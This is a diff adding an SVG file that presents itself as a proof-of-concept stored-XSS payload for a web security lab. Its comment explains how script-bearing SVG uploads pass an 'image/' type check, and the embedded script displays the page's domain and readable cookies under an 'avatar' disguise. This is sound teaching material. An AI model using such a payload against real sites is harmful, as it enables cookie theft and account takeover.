@@ -1,0 +1,24 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!--
+  xss.svg : proof-of-concept stored-XSS payload for Web Security Lab 1.
+
+  An SVG is XML, not a bitmap, so it can carry a script element. The vulnerable
+  app accepts it because the browser labels it image/svg+xml (starts with
+  "image/"). When the uploaded file's URL is opened as a page, this script runs
+  in the site's origin, which is stored XSS.
+
+  This payload is deliberately HARMLESS: it only shows what an attacker could
+  read (the page's origin and any non-HttpOnly cookies). It changes nothing.
+  (Note: XML comments may not contain a double hyphen, so none appears here.)
+-->
+<svg xmlns="http://www.w3.org/2000/svg" width="240" height="90">
+  <rect width="100%" height="100%" fill="#eeeeee"/>
+  <text x="12" y="50" font-size="16" fill="#333">just an avatar :)</text>
+  <script type="text/javascript">
+    // Runs in the context of whatever origin serves this file.
+    alert(
+      'Stored XSS executing on: ' + document.domain +
+      '\n\nCookies readable by this script:\n' + (document.cookie || '(none)')
+    );
+  </script>
+</svg>
